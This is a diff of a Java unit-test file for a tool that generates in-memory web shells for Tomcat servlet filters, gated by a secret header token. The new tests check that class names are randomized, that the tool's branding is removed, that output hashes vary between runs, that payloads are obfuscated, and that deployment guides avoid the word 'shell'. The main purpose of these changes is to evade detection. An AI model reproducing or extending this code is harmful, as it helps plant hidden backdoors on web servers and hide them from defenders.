@@ -2,14 +2,28 @@ package com.noone.javagen;
 
 import org.junit.jupiter.api.Test;
 
+import java.io.InputStream;
+import java.lang.reflect.Method;
 import java.nio.charset.StandardCharsets;
 import java.util.Base64;
+import java.util.regex.Matcher;
+import java.util.regex.Pattern;
 
 import static org.junit.jupiter.api.Assertions.*;
 
 class CliGeneratorTest {
 
     private static final String TEST_PSK = "0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef";
+    private static final String FIXTURE_PSK = "404142434445464748494a4b4c4d4e4f505152535455565758595a5b5c5d5e5f";
+    private static final int FIXTURE_TIMESTAMP = 1796800000;
+    private static final Pattern CONNECTOR_CLASS_LINE = Pattern.compile("(?m)^Connector Class: (\\S+)$");
+    private static final Pattern INJECTOR_CLASS_LINE = Pattern.compile("(?m)^Injector Class: (\\S+)$");
+
+    private static String extractGuideClass(String guide, Pattern pattern) {
+        Matcher m = pattern.matcher(guide);
+        assertTrue(m.find(), "missing expected class line in deployGuide:\n" + guide);
+        return m.group(1);
+    }
 
     private static CliRequest baseRequest(String container, String component, String packer) {
         CliRequest req = new CliRequest();
@@ -32,7 +46,7 @@ class CliGeneratorTest {
     }
 
     @Test
-    void tomcatFilterJspIsDeterministic() throws Exception {
+    void tomcatFilterJspUsesUpstreamRandomClassNames() throws Exception {
         System.setProperty("memshell.plugins.dir", "/nonexistent-noone-disabled");
         CliRequest req = baseRequest("tomcat", "filter", "jsp");
         CliResponse r1 = Main.generate(req);
@@ -46,11 +60,224 @@ class CliGeneratorTest {
         assertEquals("utf8", r1.artifacts.get(0).encoding);
         assertTrue(r1.artifacts.get(0).filename.endsWith(".jsp"));
         assertTrue(r1.artifacts.get(0).content.contains("<%"));
-        assertEquals(r1.artifacts.get(0).sha256, r2.artifacts.get(0).sha256);
-        assertEquals(r1.artifacts.get(0).content, r2.artifacts.get(0).content);
-        assertTrue(r1.deployGuide.contains("Connector Class: com.noone.gen.NoOneTomcatFilterConnector"));
+
+        String adapter1 = extractGuideClass(r1.deployGuide, CONNECTOR_CLASS_LINE);
+        String adapter2 = extractGuideClass(r2.deployGuide, CONNECTOR_CLASS_LINE);
+        String injector1 = extractGuideClass(r1.deployGuide, INJECTOR_CLASS_LINE);
+        String injector2 = extractGuideClass(r2.deployGuide, INJECTOR_CLASS_LINE);
+
+        assertFalse(adapter1.startsWith("com.noone.gen."), adapter1);
+        assertFalse(adapter1.contains("NoOne"), adapter1);
+        assertFalse(injector1.startsWith("com.noone.gen."), injector1);
+        assertFalse(injector1.contains("NoOne"), injector1);
+        assertTrue(adapter1.endsWith("Filter"), adapter1);
+        assertTrue(injector1.endsWith("Utils"), injector1);
+        assertNotEquals(adapter1, adapter2);
+        assertNotEquals(injector1, injector2);
+        assertNotEquals(r1.artifacts.get(0).sha256, r2.artifacts.get(0).sha256);
         assertFalse(r1.deployGuide.toLowerCase().contains("shell"));
         assertFalse(r1.rollbackGuide.toLowerCase().contains("shell"));
+    }
+
+    @Test
+    void explicitClassNameOverridesAdapterWithoutAppendingSuffix() throws Exception {
+        System.setProperty("memshell.plugins.dir", "/nonexistent-noone-disabled");
+        CliRequest req = baseRequest("tomcat", "filter", "jsp");
+        req.className = "com.example.custom.AuditGateFilter";
+        CliResponse resp = Main.generate(req);
+
+        String adapter = extractGuideClass(resp.deployGuide, CONNECTOR_CLASS_LINE);
+        String injector = extractGuideClass(resp.deployGuide, INJECTOR_CLASS_LINE);
+        assertEquals("com.example.custom.AuditGateFilter", adapter);
+        assertEquals("AuditGateFilter.jsp", resp.artifacts.get(0).filename);
+        assertFalse(injector.startsWith("com.example.custom."), injector);
+        assertFalse(injector.contains("NoOne"), injector);
+    }
+
+    @Test
+    void embeddedCoreConnectorUsesRandomNameSamplerClassName() throws Exception {
+        System.setProperty("memshell.plugins.dir", "/nonexistent-noone-disabled");
+        com.reajason.javaweb.memshell.config.ShellConfig shellConfig = com.reajason.javaweb.memshell.config.ShellConfig.builder()
+                .server("Tomcat")
+                .shellTool("NoOne")
+                .shellType("Filter")
+                .targetJreVersion(52)
+                .build();
+        com.reajason.javaweb.memshell.config.InjectorConfig injectorConfig = com.reajason.javaweb.memshell.config.InjectorConfig.builder()
+                .urlPattern("/*")
+                .build();
+        NoOneConnectorToolConfig toolConfig = new NoOneConnectorToolConfig();
+        toolConfig.setPskHex(FIXTURE_PSK);
+        toolConfig.setTrafficMode("header");
+        toolConfig.setTrafficName("X-NoOne-Gate");
+        toolConfig.setTrafficValue("test-gate-token");
+        String sampled1 = ClassNameRandomizer.sampleConnectorClassName();
+        String sampled2 = ClassNameRandomizer.sampleConnectorClassName();
+        assertTrue(sampled1.endsWith("Connector"), sampled1);
+        assertFalse(sampled1.contains("NoOne"), sampled1);
+        assertTrue(sampled1.contains("."), sampled1);
+        assertNotEquals(sampled1, sampled2);
+
+        byte[] rawConnector;
+        try (InputStream in = Main.class.getResourceAsStream("/META-INF/noone/NoOneConnector.class")) {
+            assertNotNull(in);
+            rawConnector = in.readAllBytes();
+        }
+        toolConfig.setConnectorBase64(Base64.getEncoder().encodeToString(rawConnector));
+        toolConfig.setConnectorClassName(sampled1);
+
+        com.reajason.javaweb.memshell.MemShellResult result = Main.generateConnector(shellConfig, injectorConfig, toolConfig);
+        assertFalse(result.getShellClassName().contains("NoOne"), result.getShellClassName());
+        assertFalse(result.getInjectorClassName().contains("NoOne"), result.getInjectorClassName());
+
+        ClassLoader loader = new ClassLoader(CliGeneratorTest.class.getClassLoader()) {
+            Class<?> define(byte[] b) {
+                return defineClass(null, b, 0, b.length);
+            }
+        };
+        Method define = loader.getClass().getDeclaredMethod("define", byte[].class);
+        define.setAccessible(true);
+        Class<?> adapterCls = (Class<?>) define.invoke(loader, (Object) result.getShellBytes());
+        Object adapter = adapterCls.getConstructor().newInstance();
+
+        Method loadBytes = adapterCls.getDeclaredMethod("loadConnectorBytes");
+        loadBytes.setAccessible(true);
+        byte[] embeddedConnBytes = (byte[]) loadBytes.invoke(null);
+        org.objectweb.asm.ClassReader cr = new org.objectweb.asm.ClassReader(embeddedConnBytes);
+        assertEquals(sampled1.replace('.', '/'), cr.getClassName());
+        assertEquals(49, ((embeddedConnBytes[6] & 0xFF) << 8) | (embeddedConnBytes[7] & 0xFF));
+
+        Method getConnector = adapterCls.getDeclaredMethod("getConnector");
+        getConnector.setAccessible(true);
+        Object connector = getConnector.invoke(adapter);
+        assertEquals(sampled1, connector.getClass().getName());
+
+        byte[] pingWire;
+        try (InputStream in = CliGeneratorTest.class.getResourceAsStream("/nnep-ping.bin")) {
+            assertNotNull(in);
+            pingWire = in.readAllBytes();
+        }
+        byte[][] outHolder = new byte[1][];
+        assertTrue(connector.equals(new Object[]{pingWire, outHolder, Integer.valueOf(FIXTURE_TIMESTAMP)}));
+        assertNotNull(outHolder[0]);
+        assertTrue(outHolder[0].length > 31);
+    }
+
+    @Test
+    void obfuscatedAdapterLoadsRenamedCoreConnector() throws Exception {
+        System.setProperty("memshell.plugins.dir", "/nonexistent-noone-disabled");
+        com.reajason.javaweb.memshell.config.ShellConfig shellConfig = com.reajason.javaweb.memshell.config.ShellConfig.builder()
+                .server("Tomcat")
+                .shellTool("NoOne")
+                .shellType("Filter")
+                .targetJreVersion(52)
+                .obfuscation(com.reajason.javaweb.memshell.config.ObfuscationConfig.enabled())
+                .obfuscationScope(com.reajason.javaweb.memshell.config.ObfuscationScope.ALL)
+                .build();
+        com.reajason.javaweb.memshell.config.InjectorConfig injectorConfig = com.reajason.javaweb.memshell.config.InjectorConfig.builder()
+                .urlPattern("/*")
+                .build();
+        NoOneConnectorToolConfig toolConfig = new NoOneConnectorToolConfig();
+        toolConfig.setPskHex(FIXTURE_PSK);
+        toolConfig.setTrafficMode("header");
+        toolConfig.setTrafficName("X-NoOne-Gate");
+        toolConfig.setTrafficValue("test-gate-token");
+        String sampled = ClassNameRandomizer.sampleConnectorClassName();
+        byte[] rawConnector;
+        try (InputStream in = Main.class.getResourceAsStream("/META-INF/noone/NoOneConnector.class")) {
+            assertNotNull(in);
+            rawConnector = in.readAllBytes();
+        }
+        toolConfig.setConnectorBase64(Base64.getEncoder().encodeToString(rawConnector));
+        toolConfig.setConnectorClassName(sampled);
+
+        com.reajason.javaweb.memshell.MemShellResult result = Main.generateConnector(shellConfig, injectorConfig, toolConfig);
+        assertTrue(result.getShellBytes().length > 0);
+
+        ClassLoader loader = new ClassLoader(CliGeneratorTest.class.getClassLoader()) {
+            Class<?> define(byte[] b) {
+                return defineClass(null, b, 0, b.length);
+            }
+        };
+        Method define = loader.getClass().getDeclaredMethod("define", byte[].class);
+        define.setAccessible(true);
+        Class<?> adapterCls = (Class<?>) define.invoke(loader, (Object) result.getShellBytes());
+        Object adapter = adapterCls.getConstructor().newInstance();
+
+        byte[] pingWire;
+        try (InputStream in = CliGeneratorTest.class.getResourceAsStream("/nnep-ping.bin")) {
+            assertNotNull(in);
+            pingWire = in.readAllBytes();
+        }
+        javax.servlet.http.HttpServletRequest req = (javax.servlet.http.HttpServletRequest) java.lang.reflect.Proxy.newProxyInstance(
+                CliGeneratorTest.class.getClassLoader(),
+                new Class<?>[]{javax.servlet.http.HttpServletRequest.class},
+                (proxy, method, args) -> {
+                    switch (method.getName()) {
+                        case "getMethod": return "POST";
+                        case "getContentLength": return pingWire.length;
+                        case "getContentLengthLong": return (long) pingWire.length;
+                        case "getHeader": return "X-NoOne-Gate".equalsIgnoreCase(String.valueOf(args[0])) ? "test-gate-token" : null;
+                        case "getHeaders":
+                            return "X-NoOne-Gate".equalsIgnoreCase(String.valueOf(args[0]))
+                                    ? java.util.Collections.enumeration(java.util.Collections.singletonList("test-gate-token"))
+                                    : java.util.Collections.emptyEnumeration();
+                        case "getInputStream":
+                            java.io.ByteArrayInputStream bis = new java.io.ByteArrayInputStream(pingWire);
+                            return new javax.servlet.ServletInputStream() {
+                                @Override public boolean isFinished() { return bis.available() == 0; }
+                                @Override public boolean isReady() { return true; }
+                                @Override public void setReadListener(javax.servlet.ReadListener l) {}
+                                @Override public int read() { return bis.read(); }
+                            };
+                        default:
+                            Class<?> rt = method.getReturnType();
+                            if (rt == boolean.class) return false;
+                            if (rt == int.class) return 0;
+                            if (rt == long.class) return 0L;
+                            return null;
+                    }
+                }
+        );
+        java.io.ByteArrayOutputStream responseBody = new java.io.ByteArrayOutputStream();
+        javax.servlet.http.HttpServletResponse resp = (javax.servlet.http.HttpServletResponse) java.lang.reflect.Proxy.newProxyInstance(
+                CliGeneratorTest.class.getClassLoader(),
+                new Class<?>[]{javax.servlet.http.HttpServletResponse.class},
+                (proxy, method, args) -> {
+                    if ("getOutputStream".equals(method.getName())) {
+                        return new javax.servlet.ServletOutputStream() {
+                            @Override public boolean isReady() { return true; }
+                            @Override public void setWriteListener(javax.servlet.WriteListener l) {}
+                            @Override public void write(int b) { responseBody.write(b); }
+                        };
+                    }
+                    Class<?> rt = method.getReturnType();
+                    if (rt == boolean.class) return false;
+                    if (rt == int.class) return 0;
+                    if (rt == long.class) return 0L;
+                    return null;
+                }
+        );
+        ((javax.servlet.Filter) adapter).doFilter(req, resp, (r, s) -> {});
+
+        Object loadedConnector = null;
+        for (java.lang.reflect.Field f : adapterCls.getDeclaredFields()) {
+            f.setAccessible(true);
+            Object val = java.lang.reflect.Modifier.isStatic(f.getModifiers()) ? f.get(null) : f.get(adapter);
+            if (val != null && sampled.equals(val.getClass().getName())) {
+                loadedConnector = val;
+                break;
+            }
+        }
+        assertNotNull(loadedConnector, "obfuscated adapter must instantiate renamed core connector: " + sampled);
+        byte[][] outHolder = new byte[1][];
+        assertTrue(loadedConnector.equals(new Object[]{pingWire, outHolder, Integer.valueOf(FIXTURE_TIMESTAMP)}));
+        assertNotNull(outHolder[0]);
+        assertTrue(outHolder[0].length > 31);
+
+        String pluginName = ClassNameRandomizer.samplePluginClassName();
+        assertTrue(pluginName.endsWith("Plugin"), pluginName);
+        assertTrue(pluginName.contains("."), pluginName);
     }
 
     @Test
@@ -61,9 +288,14 @@ class CliGeneratorTest {
         CliResponse r1 = Main.generate(snakeReq);
         CliResponse r2 = Main.generate(upstreamReq);
 
-        assertEquals(r1.artifacts.get(0).sha256, r2.artifacts.get(0).sha256);
         assertTrue(r1.deployGuide.contains("Target: tomcat / JakartaFilter (JDK 17)"));
-        assertTrue(r1.deployGuide.contains("Connector Class: com.noone.gen.NoOneTomcatJakartaFilterConnector"));
+        assertTrue(r2.deployGuide.contains("Target: tomcat / JakartaFilter (JDK 17)"));
+        String adapter1 = extractGuideClass(r1.deployGuide, CONNECTOR_CLASS_LINE);
+        String adapter2 = extractGuideClass(r2.deployGuide, CONNECTOR_CLASS_LINE);
+        assertTrue(adapter1.endsWith("Filter"), adapter1);
+        assertTrue(adapter2.endsWith("Filter"), adapter2);
+        assertFalse(adapter1.contains("NoOne"), adapter1);
+        assertFalse(adapter2.contains("NoOne"), adapter2);
     }
 
     @Test
@@ -229,7 +461,14 @@ class CliGeneratorTest {
         assertEquals(1, defaultResp.artifacts.size());
         assertTrue(defaultResp.artifacts.get(0).filename.endsWith(".b64.txt"));
         assertEquals("utf8", defaultResp.artifacts.get(0).encoding);
-        assertEquals(explicitResp.artifacts.get(0).sha256, defaultResp.artifacts.get(0).sha256);
+        assertTrue(defaultResp.deployGuide.contains("Packer: DefaultBase64"));
+        assertTrue(explicitResp.deployGuide.contains("Packer: DefaultBase64"));
+        byte[] decodedDefault = Base64.getDecoder().decode(defaultResp.artifacts.get(0).content.trim());
+        byte[] decodedExplicit = Base64.getDecoder().decode(explicitResp.artifacts.get(0).content.trim());
+        assertEquals((byte) 0xCA, decodedDefault[0]);
+        assertEquals((byte) 0xFE, decodedDefault[1]);
+        assertEquals((byte) 0xCA, decodedExplicit[0]);
+        assertEquals((byte) 0xFE, decodedExplicit[1]);
     }
 
     @Test
